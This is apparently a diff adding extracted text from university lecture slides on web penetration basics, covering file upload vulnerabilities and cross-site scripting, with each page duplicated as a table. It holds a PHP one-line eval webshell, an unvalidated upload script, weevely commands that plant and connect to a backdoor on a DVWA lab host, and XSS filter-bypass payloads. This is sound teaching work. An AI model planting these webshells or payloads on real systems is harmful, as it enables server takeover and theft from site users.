@@ -1,0 +1,1084 @@
+# 14：第十一章   WEB渗透实战基础.pdf
+共 65 页
+
+
+## 第 1 页
+软件安全
+Software Security
+李想
+lixiang@nankai.edu.cn
+南开大学密码与网络空间安全学院
+2025-2026学年第二学期
+
+### 表格 1
+
+|  |
+|---|
+| 软件安全
+Software Security
+李想
+lixiang@nankai.edu.cn
+南开大学密码与网络空间安全学院
+2025-2026学年第二学期 |
+
+## 第 2 页
+第十一章 WEB渗透实战基础
+q知识点一：文件上传漏洞
+q知识点二：跨站脚本攻击
+
+### 表格 1
+
+|  |
+|---|
+| 第十一章 WEB渗透实战基础
+q知识点一：文件上传漏洞
+q知识点二：跨站脚本攻击 |
+
+## 第 3 页
+知识点一
+文件上传漏洞
+
+### 表格 1
+
+|  |
+|---|
+| 知识点一
+文件上传漏洞 |
+
+## 第 4 页
+4
+
+## 第 5 页
+文件上传漏洞
+指网络攻击者上传了一个可执行的文件到服务器并执行。这里上传的文件可以是木马，病毒，恶意脚本或者
+WebShell等。这种攻击方式是最为直接和有效的，部分文件上传漏洞的利用技术门槛非常的低，对于攻击者
+来说很容易实施。
+这里需要特别说明的是上传漏洞的利用经常会使用WebShell，
+而WebShell的植入远不止文件上传这一种方式。
+5
+
+### 表格 1
+
+|  |
+|---|
+| 文件上传漏洞
+指网络攻击者上传了一个可执行的文件到服务器并执行。这里上传的文件可以是木马，病毒，恶意脚本或者
+WebShell等。这种攻击方式是最为直接和有效的，部分文件上传漏洞的利用技术门槛非常的低，对于攻击者
+来说很容易实施。
+这里需要特别说明的是上传漏洞的利用经常会使用WebShell，
+而WebShell的植入远不止文件上传这一种方式。
+5 |
+
+## 第 6 页
+WebShell
+WebShell就是以asp、php、jsp或者cgi等网页文件形式存在的一种命令执行环境，
+也可以将其称之为一种网页后门。
+6
+
+### 表格 1
+
+|  |
+|---|
+| WebShell
+WebShell就是以asp、php、jsp或者cgi等网页文件形式存在的一种命令执行环境，
+也可以将其称之为一种网页后门。
+6 |
+
+## 第 7 页
+WebShell
+除此之外，通过一句话木马的小马来提交功能更强大的大马可以更容易通过应用本身的检测。
+举例，编写test.php，存储到PHPNOW的Web目录下，代码如下：
+<?php eval($_POST['uname']); ?>
+<form id="form1" name="form1" method="post" action="test.php">
+<input name="uname" type="text" id="uname" />
+<input type="submit" name="Submit" value="提交" />
+</form>
+7
+
+### 表格 1
+
+|  |
+|---|
+| WebShell
+除此之外，通过一句话木马的小马来提交功能更强大的大马可以更容易通过应用本身的检测。
+举例，编写test.php，存储到PHPNOW的Web目录下，代码如下：
+<?php eval($_POST['uname']); ?>
+<form id="form1" name="form1" method="post" action="test.php">
+<input name="uname" type="text" id="uname" />
+<input type="submit" name="Submit" value="提交" />
+</form>
+7 |
+
+## 第 8 页
+在输入框中输入“phpinfo();”运行后：
+8
+
+### 表格 1
+
+|  |
+|---|
+| 在输入框中输入“phpinfo();”运行后：
+8 |
+
+## 第 9 页
+文件上传漏洞原理
+大部分的网站和应用系统都有上传功能，如用户头像上传，图片上传，文档上传等。
+一些文件上传功能实现代码没有严格限制用户上传的文件后缀以
+及文件类型，导致允许攻击者向某个可通过Web访问的目录上传
+任意PHP文件，并能够将这些文件传递给PHP解释器，就可以在远
+程服务器上执行任意PHP脚本。
+当系统存在文件上传漏洞时攻击者可以将病毒，木马，
+WebShell，其他恶意脚本或者是包含了脚本的图片上传到服务
+器，这些文件将对攻击者后续攻击提供便利。根据具体漏洞的差
+异，此处上传的脚本可以是正常后缀的PHP，ASP以及JSP脚本，
+也可以是篡改后缀后的这几类脚本。
+9
+
+### 表格 1
+
+|  |
+|---|
+| 文件上传漏洞原理
+大部分的网站和应用系统都有上传功能，如用户头像上传，图片上传，文档上传等。
+一些文件上传功能实现代码没有严格限制用户上传的文件后缀以
+及文件类型，导致允许攻击者向某个可通过Web访问的目录上传
+任意PHP文件，并能够将这些文件传递给PHP解释器，就可以在远
+程服务器上执行任意PHP脚本。
+当系统存在文件上传漏洞时攻击者可以将病毒，木马，
+WebShell，其他恶意脚本或者是包含了脚本的图片上传到服务
+器，这些文件将对攻击者后续攻击提供便利。根据具体漏洞的差
+异，此处上传的脚本可以是正常后缀的PHP，ASP以及JSP脚本，
+也可以是篡改后缀后的这几类脚本。
+9 |
+
+## 第 10 页
+10
+
+### 表格 1
+
+|  |
+|---|
+| 10 |
+
+## 第 11 页
+<form action="" enctype="multipart/form-data" method="post"
+name="uploadfile">上传文件：
+<input type="file" name="upfile" /><br>
+<input type="submit" value="上传" /></form>
+<?php
+if( is_uploaded_file($_FILES['upfile']['tmp_name'])){
+$upfile=$_FILES["upfile"];
+一个
+php
+//获取数组里面的值
+文件上传
+$name=$upfile[“name”]; //上传文件的文件名
+$type=$upfile[“type”]; //上传文件的类型
+代码示例
+$size=$upfile[“size”]; //上传文件的大小
+$tmp_name=$upfile[“tmp_name”]; //上传文件的临时存放路径
+$error=$upfile[“error”]; //上传后系统返回的值
+//把上传的临时文件移动到up目录下面
+move_uploaded_file($tmp_name,'up/'.$name);
+$destination="up/".$name;
+echo $destination; } ?>
+11
+
+### 表格 1
+
+|  |
+|---|
+| <form action="" enctype="multipart/form-data" method="post"
+name="uploadfile">上传文件：
+<input type="file" name="upfile" /><br>
+<input type="submit" value="上传" /></form>
+<?php
+if( is_uploaded_file($_FILES['upfile']['tmp_name'])){
+$upfile=$_FILES["upfile"];
+一个
+php
+//获取数组里面的值
+文件上传
+$name=$upfile[“name”]; //上传文件的文件名
+$type=$upfile[“type”]; //上传文件的类型
+代码示例
+$size=$upfile[“size”]; //上传文件的大小
+$tmp_name=$upfile[“tmp_name”]; //上传文件的临时存放路径
+$error=$upfile[“error”]; //上传后系统返回的值
+//把上传的临时文件移动到up目录下面
+move_uploaded_file($tmp_name,'up/'.$name);
+$destination="up/".$name;
+echo $destination; } ?>
+11 |
+
+## 第 12 页
+课堂练习 （单选题 分）
+1 - 1
+Ø 文件上传漏洞产生的原因是？
+滥用了文件上传插件
+A
+缺少上传文件信息的输入检测
+B
+缺少对一句话木马的检测机制
+C
+缺少对Webshell的检测机制
+D
+12
+
+### 表格 1
+
+|  |
+|---|
+| 课堂练习 （单选题 分）
+1 - 1
+Ø 文件上传漏洞产生的原因是？
+滥用了文件上传插件
+A
+缺少上传文件信息的输入检测
+B
+缺少对一句话木马的检测机制
+C
+缺少对Webshell的检测机制
+D
+12 |
+
+## 第 13 页
+实验一
+安装OWASP测试环境，在其中的DVWA里实现一句话木马的上传。并用Kail Linux中的自带的webshell工具
+weevely连接后门，获取服务器权限。
+13
+
+### 表格 1
+
+|  |
+|---|
+| 实验一
+安装OWASP测试环境，在其中的DVWA里实现一句话木马的上传。并用Kail Linux中的自带的webshell工具
+weevely连接后门，获取服务器权限。
+13 |
+
+## 第 14 页
+通过用户名user密码user登录，将网页左下端的DVWA Security设置为Low。然后选择Upload，如下：
+14
+
+### 表格 1
+
+|  |
+|---|
+| 通过用户名user密码user登录，将网页左下端的DVWA Security设置为Low。然后选择Upload，如下：
+14 |
+
+## 第 15 页
+然后，打开Kali Linux终端，输入命令weevely，可以看到基本的使用方法。效果如下：
+15
+
+### 表格 1
+
+|  |
+|---|
+| 然后，打开Kali Linux终端，输入命令weevely，可以看到基本的使用方法。效果如下：
+15 |
+
+## 第 16 页
+按照提示的使用方法，输入命令weevely generate pass shell.php 来生成一句话木马
+shell.php，连接密码是pass。执行效果如下：
+相比一句话木马，所产生的webshell将具有更强大的后门能力、免杀能力
+16
+
+### 表格 1
+
+|  |
+|---|
+| 按照提示的使用方法，输入命令weevely generate pass shell.php 来生成一句话木马
+shell.php，连接密码是pass。执行效果如下：
+相比一句话木马，所产生的webshell将具有更强大的后门能力、免杀能力
+16 |
+
+## 第 17 页
+回到上传页面点击Browse按钮，将我们生成的文件shell.php进行上传。效果如下：
+可以看到文件上传成功，并且页面回显出我们上传文件的路径。
+17
+
+### 表格 1
+
+|  |
+|---|
+| 回到上传页面点击Browse按钮，将我们生成的文件shell.php进行上传。效果如下：
+可以看到文件上传成功，并且页面回显出我们上传文件的路径。
+17 |
+
+## 第 18 页
+打开终端，使用命令weevely http://192.168.209.136/dvwa/hackable/uploads/shell.php pass连接后
+门，拿到服务器权限。这个时候就相当于ssh远程连接了服务器，可以任意命令执行了，效果如下：
+执行ls命令，可以看到当前目录下的文件，其中就有我们上传的shell.php。
+18
+
+### 表格 1
+
+|  |
+|---|
+| 打开终端，使用命令weevely http://192.168.209.136/dvwa/hackable/uploads/shell.php pass连接后
+门，拿到服务器权限。这个时候就相当于ssh远程连接了服务器，可以任意命令执行了，效果如下：
+执行ls命令，可以看到当前目录下的文件，其中就有我们上传的shell.php。
+18 |
+
+## 第 19 页
+实验二
+点击View Source查看上传文件的源代码，比较三种不同安全级别的
+代码有什么不同？？思考要做到安全的文件上传，服务端应该从哪些
+角度对用户上传的文件进行检测。
+19
+
+### 表格 1
+
+|  |
+|---|
+| 实验二
+点击View Source查看上传文件的源代码，比较三种不同安全级别的
+代码有什么不同？？思考要做到安全的文件上传，服务端应该从哪些
+角度对用户上传的文件进行检测。
+19 |
+
+## 第 20 页
+超详细文件上传漏洞总结分析
+20
+https://cloud.tencent.com/developer/article/1938541
+
+### 表格 1
+
+|  |
+|---|
+| 超详细文件上传漏洞总结分析
+20
+https://cloud.tencent.com/developer/article/1938541 |
+
+## 第 21 页
+文件上传漏洞高危触发点
+21
+https://cloud.tencent.com/developer/article/1938541
+
+### 表格 1
+
+|  |
+|---|
+| 文件上传漏洞高危触发点
+21
+https://cloud.tencent.com/developer/article/1938541 |
+
+## 第 22 页
+前端：检测及绕过
+22
+https://cloud.tencent.com/developer/article/1938541
+
+### 表格 1
+
+|  |
+|---|
+| 前端：检测及绕过
+22
+https://cloud.tencent.com/developer/article/1938541 |
+
+## 第 23 页
+前端检测及绕过
+23
+https://cloud.tencent.com/developer/article/1938541
+
+### 表格 1
+
+|  |
+|---|
+| 前端检测及绕过
+23
+https://cloud.tencent.com/developer/article/1938541 |
+
+## 第 24 页
+后端：后缀名检测及绕过
+24
+https://cloud.tencent.com/developer/article/1938541
+
+### 表格 1
+
+|  |
+|---|
+| 后端：后缀名检测及绕过
+24
+https://cloud.tencent.com/developer/article/1938541 |
+
+## 第 25 页
+后端：后缀名检测及绕过
+25
+https://cloud.tencent.com/developer/article/1938541
+
+### 表格 1
+
+|  |
+|---|
+| 后端：后缀名检测及绕过
+25
+https://cloud.tencent.com/developer/article/1938541 |
+
+## 第 26 页
+后端：后缀名检测及绕过
+26
+https://cloud.tencent.com/developer/article/1938541
+
+### 表格 1
+
+|  |
+|---|
+| 后端：后缀名检测及绕过
+26
+https://cloud.tencent.com/developer/article/1938541 |
+
+## 第 27 页
+后端：后缀名检测及绕过
+27
+https://cloud.tencent.com/developer/article/1938541
+
+### 表格 1
+
+|  |
+|---|
+| 后端：后缀名检测及绕过
+27
+https://cloud.tencent.com/developer/article/1938541 |
+
+## 第 28 页
+后端：后缀名检测及绕过（ 截断）
+00
+28
+https://cloud.tencent.com/developer/article/1938541
+
+### 表格 1
+
+|  |
+|---|
+| 后端：后缀名检测及绕过（ 截断）
+00
+28
+https://cloud.tencent.com/developer/article/1938541 |
+
+## 第 29 页
+后端： 检测及绕过
+MIME
+29
+https://cloud.tencent.com/developer/article/1938541
+
+### 表格 1
+
+|  |
+|---|
+| 后端： 检测及绕过
+MIME
+29
+https://cloud.tencent.com/developer/article/1938541 |
+
+## 第 30 页
+后端： 检测及绕过
+MIME
+30
+https://cloud.tencent.com/developer/article/1938541
+
+### 表格 1
+
+|  |
+|---|
+| 后端： 检测及绕过
+MIME
+30
+https://cloud.tencent.com/developer/article/1938541 |
+
+## 第 31 页
+后端：文件头检测及绕过
+31
+https://cloud.tencent.com/developer/article/1938541
+
+### 表格 1
+
+|  |
+|---|
+| 后端：文件头检测及绕过
+31
+https://cloud.tencent.com/developer/article/1938541 |
+
+## 第 32 页
+后端：内容检测及绕过
+32
+https://cloud.tencent.com/developer/article/1938541
+
+### 表格 1
+
+|  |
+|---|
+| 后端：内容检测及绕过
+32
+https://cloud.tencent.com/developer/article/1938541 |
+
+## 第 33 页
+后端：内容检测及绕过
+33
+https://cloud.tencent.com/developer/article/1938541
+
+### 表格 1
+
+|  |
+|---|
+| 后端：内容检测及绕过
+33
+https://cloud.tencent.com/developer/article/1938541 |
+
+## 第 34 页
+后端：内容检测及绕过
+34
+https://cloud.tencent.com/developer/article/1938541
+
+### 表格 1
+
+|  |
+|---|
+| 后端：内容检测及绕过
+34
+https://cloud.tencent.com/developer/article/1938541 |
+
+## 第 35 页
+知识点二
+跨站脚本攻击
+
+### 表格 1
+
+|  |
+|---|
+| 知识点二
+跨站脚本攻击 |
+
+## 第 36 页
+36
+
+## 第 37 页
+XSS（Cross Site Scripting）在OWASP 2013年度Web应用程序十大漏洞中位居第三。
+Web应用程序经常存在XSS漏洞。跨站脚本攻击与SQL注入攻击区别在于：XSS主要影响
+的是Web应用程序的用户，而SQL注入则主要影响Web应用程序自身。
+37
+https://owasp.org/www-project-top-ten/2017/A7_2017-Cross-Site_Scripting_(XSS)
+
+### 表格 1
+
+|  |
+|---|
+| XSS（Cross Site Scripting）在OWASP 2013年度Web应用程序十大漏洞中位居第三。
+Web应用程序经常存在XSS漏洞。跨站脚本攻击与SQL注入攻击区别在于：XSS主要影响
+的是Web应用程序的用户，而SQL注入则主要影响Web应用程序自身。
+37
+https://owasp.org/www-project-top-ten/2017/A7_2017-Cross-Site_Scripting_(XSS) |
+
+## 第 38 页
+“脚本”的含义
+现在大多数网站都使用JavaScript或VBScript来执行计算、页面格式化、cookie管理以及其他客户动作。这
+类脚本是在浏览网站的用户的计算机（客户机）上运行的，而不是在Web服务器自身中运行。
+38
+https://www.runoob.com/web/web-javascript.html
+
+### 表格 1
+
+|  |
+|---|
+| “脚本”的含义
+现在大多数网站都使用JavaScript或VBScript来执行计算、页面格式化、cookie管理以及其他客户动作。这
+类脚本是在浏览网站的用户的计算机（客户机）上运行的，而不是在Web服务器自身中运行。
+38
+https://www.runoob.com/web/web-javascript.html |
+
+## 第 39 页
+下面是一个简单的脚本示例：
+现在大多数网站都使用JavaScript或VBScript来执行计算、页面格式化、cookie管理以及其他客户动作。这
+类脚本是在浏览网站的用户的计算机（客户机）上运行的，而不是在Web服务器自身中运行。
+在这个简单的实例中，该网页通过JavaScript指示Web浏览器将该文
+本A script was used to display this text输出。
+39
+
+### 表格 1
+
+|  |
+|---|
+| 下面是一个简单的脚本示例：
+现在大多数网站都使用JavaScript或VBScript来执行计算、页面格式化、cookie管理以及其他客户动作。这
+类脚本是在浏览网站的用户的计算机（客户机）上运行的，而不是在Web服务器自身中运行。
+在这个简单的实例中，该网页通过JavaScript指示Web浏览器将该文
+本A script was used to display this text输出。
+39 |
+
+## 第 40 页
+当浏览器执行该脚本时，最终的页面如下图所示：
+40
+
+### 表格 1
+
+|  |
+|---|
+| 当浏览器执行该脚本时，最终的页面如下图所示：
+40 |
+
+## 第 41 页
+浏览该网站的用户不会察觉到本地运行的脚本对网页的内容进行了转换。从浏览器呈现的视图来看，它看上
+去与静态HTML页面没有任何的区别。只有当用户查看HTML源代码时才可能看到JavaScript，
+如下图所示：
+41
+
+### 表格 1
+
+|  |
+|---|
+| 浏览该网站的用户不会察觉到本地运行的脚本对网页的内容进行了转换。从浏览器呈现的视图来看，它看上
+去与静态HTML页面没有任何的区别。只有当用户查看HTML源代码时才可能看到JavaScript，
+如下图所示：
+41 |
+
+## 第 42 页
+大多数浏览器都包含脚本支持，而且通常情况下是默认启用的。启用并使用脚本并不是XSS漏洞存在的原
+因。只有当Web应用程序开发人员犯错误时才会变得危险。
+下面的脚本是安全的：
+<script>
+function myFunction()
+{
+alert("Hello World!");
+}
+</script>
+42
+https://greasyfork.org/zh-CN
+
+### 表格 1
+
+|  |
+|---|
+| 大多数浏览器都包含脚本支持，而且通常情况下是默认启用的。启用并使用脚本并不是XSS漏洞存在的原
+因。只有当Web应用程序开发人员犯错误时才会变得危险。
+下面的脚本是安全的：
+<script>
+function myFunction()
+{
+alert("Hello World!");
+}
+</script>
+42
+https://greasyfork.org/zh-CN |
+
+## 第 43 页
+跨站脚本的含义
+XSS根据其特征和利用手法的不同，主要分成两大类型：
+反射式跨站脚本也称作非持久型、参数型跨站脚本。
+主要用于将恶意脚本附加到URL地址的参数中，下面是
+一个简单的存在漏洞的php页面：
+43
+
+### 表格 1
+
+|  |
+|---|
+| 跨站脚本的含义
+XSS根据其特征和利用手法的不同，主要分成两大类型：
+反射式跨站脚本也称作非持久型、参数型跨站脚本。
+主要用于将恶意脚本附加到URL地址的参数中，下面是
+一个简单的存在漏洞的php页面：
+43 |
+
+## 第 44 页
+反射式跨站脚本
+44
+https://blog.csdn.net/cui_yonghua/article/details/126579098
+
+### 表格 1
+
+|  |
+|---|
+| 反射式跨站脚本
+44
+https://blog.csdn.net/cui_yonghua/article/details/126579098 |
+
+## 第 45 页
+反射式跨站脚本
+45
+https://www.cnblogs.com/phpstudy2015-6/p/6767032.html
+
+### 表格 1
+
+|  |
+|---|
+| 反射式跨站脚本
+45
+https://www.cnblogs.com/phpstudy2015-6/p/6767032.html |
+
+## 第 46 页
+这个php页面将传入的参数name未经过有效性检验而直接写入到响应结果中，
+所以这个页面容易受到XSS攻击。
+46
+
+### 表格 1
+
+|  |
+|---|
+| 这个php页面将传入的参数name未经过有效性检验而直接写入到响应结果中，
+所以这个页面容易受到XSS攻击。
+46 |
+
+## 第 47 页
+如果攻击者输入如下脚本:<script>alert(‘xss’)</script>。如下图可以看出，传入的脚本在客户端服务
+器中得以执行。这个警告框证明此Web应用程序存在可被反射式XSS攻击的漏洞。
+47
+
+### 表格 1
+
+|  |
+|---|
+| 如果攻击者输入如下脚本:<script>alert(‘xss’)</script>。如下图可以看出，传入的脚本在客户端服务
+器中得以执行。这个警告框证明此Web应用程序存在可被反射式XSS攻击的漏洞。
+47 |
+
+## 第 48 页
+存储式跨站脚本又称为持久型跨站脚本，比反射式跨站脚
+本更具有威胁性，并且可能影响到Web服务器自身的安全。
+p 存储式XSS与反射式XSS类似的地方在于，会在Web应用程
+序的网页中显示未经编码的攻击者脚本。
+p 它们的区别在于，存储式XSS中的脚本并非来自于Web应
+用程序请求；相反，脚本是由Web应用程序进行存储的，
+并且会将其其作为内容显示给浏览用户。
+例如，如果论坛或博客网站允许用户上传内容而不进行适当的有效性
+检查或编码，那么这个网站就容易受到存储式XSS攻击。
+48
+
+### 表格 1
+
+|  |
+|---|
+| 存储式跨站脚本又称为持久型跨站脚本，比反射式跨站脚
+本更具有威胁性，并且可能影响到Web服务器自身的安全。
+p 存储式XSS与反射式XSS类似的地方在于，会在Web应用程
+序的网页中显示未经编码的攻击者脚本。
+p 它们的区别在于，存储式XSS中的脚本并非来自于Web应
+用程序请求；相反，脚本是由Web应用程序进行存储的，
+并且会将其其作为内容显示给浏览用户。
+例如，如果论坛或博客网站允许用户上传内容而不进行适当的有效性
+检查或编码，那么这个网站就容易受到存储式XSS攻击。
+48 |
+
+## 第 49 页
+存储式跨站脚本
+49
+https://blog.csdn.net/cui_yonghua/article/details/126579098
+
+### 表格 1
+
+|  |
+|---|
+| 存储式跨站脚本
+49
+https://blog.csdn.net/cui_yonghua/article/details/126579098 |
+
+## 第 50 页
+存储式跨站脚本
+50
+https://www.cnblogs.com/phpstudy2015-6/p/6767032.html
+
+### 表格 1
+
+|  |
+|---|
+| 存储式跨站脚本
+50
+https://www.cnblogs.com/phpstudy2015-6/p/6767032.html |
+
+## 第 51 页
+在这个示例中，我们向该留言板提交攻击脚本，该脚本会存储在其后台数据库服务器，
+每当用户查看留言板时，则会弹出对话框：
+51
+
+### 表格 1
+
+|  |
+|---|
+| 在这个示例中，我们向该留言板提交攻击脚本，该脚本会存储在其后台数据库服务器，
+每当用户查看留言板时，则会弹出对话框：
+51 |
+
+## 第 52 页
+的攻击途径
+XSS
+上面演示的XSS攻击只是显示一个警告框，但是在现实的攻击案例中，攻击者有可能进行更具破坏性的攻
+击。例如。恶意脚本可以将cookie值上传到攻击者的网站，从而有可能让攻击者以该用户的身份登入或恢复
+正在进行中的会话。脚本还可以改写页面内容，使其看上去已经被涂鸦。
+52
+
+### 表格 1
+
+|  |
+|---|
+| 的攻击途径
+XSS
+上面演示的XSS攻击只是显示一个警告框，但是在现实的攻击案例中，攻击者有可能进行更具破坏性的攻
+击。例如。恶意脚本可以将cookie值上传到攻击者的网站，从而有可能让攻击者以该用户的身份登入或恢复
+正在进行中的会话。脚本还可以改写页面内容，使其看上去已经被涂鸦。
+52 |
+
+## 第 53 页
+还可以轻易地实施下面的任何攻击：
+JavaScript
+53
+
+### 表格 1
+
+|  |
+|---|
+| 还可以轻易地实施下面的任何攻击：
+JavaScript
+53 |
+
+## 第 54 页
+跨站脚本攻击的危害
+一般来说，存储式XSS的风险会高于反射式XSS。因为存储式XSS会保存在服务器上，有可能会跨页面存在。
+它不改变页面URL的原有结构，因此有时候还能逃过一些IDS的检测。比如IE8的XSS Filter和Firefox的
+Noscript Extension，都会检查地址栏中的地址是否包含XSS脚本。而跨页面的存储式XSS可能会绕过这些检
+测工具。
+54
+https://galiyy.github.io/2019/10/01
+
+### 表格 1
+
+|  |
+|---|
+| 跨站脚本攻击的危害
+一般来说，存储式XSS的风险会高于反射式XSS。因为存储式XSS会保存在服务器上，有可能会跨页面存在。
+它不改变页面URL的原有结构，因此有时候还能逃过一些IDS的检测。比如IE8的XSS Filter和Firefox的
+Noscript Extension，都会检查地址栏中的地址是否包含XSS脚本。而跨页面的存储式XSS可能会绕过这些检
+测工具。
+54
+https://galiyy.github.io/2019/10/01 |
+
+## 第 55 页
+课堂练习 （单选题 分）
+2 - 1
+Ø 有关反射式跨站脚本，说法错误的是？
+可以在客户端浏览器中执行
+A
+通过附加URL参数来实施攻击
+B
+非持久型跨站脚本
+C
+能逃过基于URL地址的跨站脚本检测
+D
+55
+
+### 表格 1
+
+|  |
+|---|
+| 课堂练习 （单选题 分）
+2 - 1
+Ø 有关反射式跨站脚本，说法错误的是？
+可以在客户端浏览器中执行
+A
+通过附加URL参数来实施攻击
+B
+非持久型跨站脚本
+C
+能逃过基于URL地址的跨站脚本检测
+D
+55 |
+
+## 第 56 页
+实验三
+对如下示例代码的php网页进行XSS攻击，实现简单的弹窗效果即可
+56
+
+### 表格 1
+
+|  |
+|---|
+| 实验三
+对如下示例代码的php网页进行XSS攻击，实现简单的弹窗效果即可
+56 |
+
+## 第 57 页
+57
+
+### 表格 1
+
+|  |
+|---|
+| 57 |
+
+## 第 58 页
+首先从黑盒测试的角度来进行实验：访问URL：http://192.168.19.131/xss_test.php
+页面显示效果如下：
+58
+
+### 表格 1
+
+|  |
+|---|
+| 首先从黑盒测试的角度来进行实验：访问URL：http://192.168.19.131/xss_test.php
+页面显示效果如下：
+58 |
+
+## 第 59 页
+如图可以看到一个Submit按钮和输入框，并且还有标题提示XSS。于是输入上面学过最简单的XSS脚本：
+<script>alert(‘xss')</script>来进行测试。点击Submit按钮以后，效果如下：
+59
+
+### 表格 1
+
+|  |
+|---|
+| 如图可以看到一个Submit按钮和输入框，并且还有标题提示XSS。于是输入上面学过最简单的XSS脚本：
+<script>alert(‘xss')</script>来进行测试。点击Submit按钮以后，效果如下：
+59 |
+
+## 第 60 页
+结果发现Hello后面出现了我们输入的内容，并且输入框中的回显过滤了script关键字，这个时候考虑后台
+只是最简单的一次过滤。于是可以利用双写关键字绕过，构造脚本：
+<scrscriptipt>alert(‘xss')</scscriptript>测试。执行效果如下：
+60
+
+### 表格 1
+
+|  |
+|---|
+| 结果发现Hello后面出现了我们输入的内容，并且输入框中的回显过滤了script关键字，这个时候考虑后台
+只是最简单的一次过滤。于是可以利用双写关键字绕过，构造脚本：
+<scrscriptipt>alert(‘xss')</scscriptript>测试。执行效果如下：
+60 |
+
+## 第 61 页
+现虽然输入框中的回显确实是我们想要攻击的脚本，但是代码并没有执行。因为在黑盒测试情况下，我们并
+不能看到全部代码的整个逻辑，所以无法判断问题到底出在哪里。这个时候我们可以 在页面点击右键查看源
+码，尝试从源码片段中分析问题。右键源码如下：
+Htmlspecialchars函数可以有
+如果可以成功执行alert函数的
+效防止XSS脚本攻击，是一个
+话，页面将会跳出一个确认
+过滤函数，实现预定义字符的
+框，显示Congratulations~
+转换
+分析这行代码知道，虽然我们成功的插
+入了<script></script>标签组,但是我们
+并没有跳出input的标签，使得我们的脚
+本仅仅可以回显而不能利用。
+61
+
+### 表格 1
+
+|  |
+|---|
+| 现虽然输入框中的回显确实是我们想要攻击的脚本，但是代码并没有执行。因为在黑盒测试情况下，我们并
+不能看到全部代码的整个逻辑，所以无法判断问题到底出在哪里。这个时候我们可以 在页面点击右键查看源
+码，尝试从源码片段中分析问题。右键源码如下：
+Htmlspecialchars函数可以有
+如果可以成功执行alert函数的
+效防止XSS脚本攻击，是一个
+话，页面将会跳出一个确认
+过滤函数，实现预定义字符的
+框，显示Congratulations~
+转换
+分析这行代码知道，虽然我们成功的插
+入了<script></script>标签组,但是我们
+并没有跳出input的标签，使得我们的脚
+本仅仅可以回显而不能利用。
+61 |
+
+## 第 62 页
+这个时候的思路就是想办法将前面的<input>标签闭合，于是构造如下脚本：
+"><scrscriptipt>alert('XSS')</scscriptript><!—
+弹处确认框，XSS攻击成功。执行效果如下：
+重要提醒：如果实践过程出
+现错误，通常表现为输入的
+双引号不能正常被处理，是
+因为php服务器自动会对输入
+的双引号等进行转义，以预
+防用户构造特殊输入进行攻
+击，比如本实验所进行的攻
+击。为了确保实验可以成功
+运行，请在phpnow安装目录
+下搜索文件php-
+apache2handler.ini，并将
+“magic_quotes_gpc = On”
+设置为“magic_quotes_gpc
+= Off”。
+62
+
+### 表格 1
+
+|  |
+|---|
+| 这个时候的思路就是想办法将前面的<input>标签闭合，于是构造如下脚本：
+"><scrscriptipt>alert('XSS')</scscriptript><!—
+弹处确认框，XSS攻击成功。执行效果如下：
+重要提醒：如果实践过程出
+现错误，通常表现为输入的
+双引号不能正常被处理，是
+因为php服务器自动会对输入
+的双引号等进行转义，以预
+防用户构造特殊输入进行攻
+击，比如本实验所进行的攻
+击。为了确保实验可以成功
+运行，请在phpnow安装目录
+下搜索文件php-
+apache2handler.ini，并将
+“magic_quotes_gpc = On”
+设置为“magic_quotes_gpc
+= Off”。
+62 |
+
+## 第 63 页
+扩展思考
+必须是javascript脚本吗？
+请同学们继续实验并与大家分享经验……
+63
+
+### 表格 1
+
+|  |
+|---|
+| 扩展思考
+必须是javascript脚本吗？
+请同学们继续实验并与大家分享经验……
+63 |
+
+## 第 64 页
+作业十一： 脚本攻击（附件题 分）
+XSS - 100
+Ø 题目：复现课本第十一章实验三，通过img和script两类方式实现跨站脚本
+攻击，撰写实验报告。有能力者，可以自己撰写更安全的过滤程序。
+Ø 提示：请使用“实验报告模板.docx”。
+Ø DDL：一周（下周二中午12:00:00）
+Ø 津南实验楼A区204
+64
+
+### 表格 1
+
+|  |
+|---|
+| 作业十一： 脚本攻击（附件题 分）
+XSS - 100
+Ø 题目：复现课本第十一章实验三，通过img和script两类方式实现跨站脚本
+攻击，撰写实验报告。有能力者，可以自己撰写更安全的过滤程序。
+Ø 提示：请使用“实验报告模板.docx”。
+Ø DDL：一周（下周二中午12:00:00）
+Ø 津南实验楼A区204
+64 |
+
+## 第 65 页
+软件安全
+Software Security
+李想
+lixiang@nankai.edu.cn
+南开大学密码与网络空间安全学院
+2025-2026学年第二学期
+
+### 表格 1
+
+|  |
+|---|
+| 软件安全
+Software Security
+李想
+lixiang@nankai.edu.cn
+南开大学密码与网络空间安全学院
+2025-2026学年第二学期 |
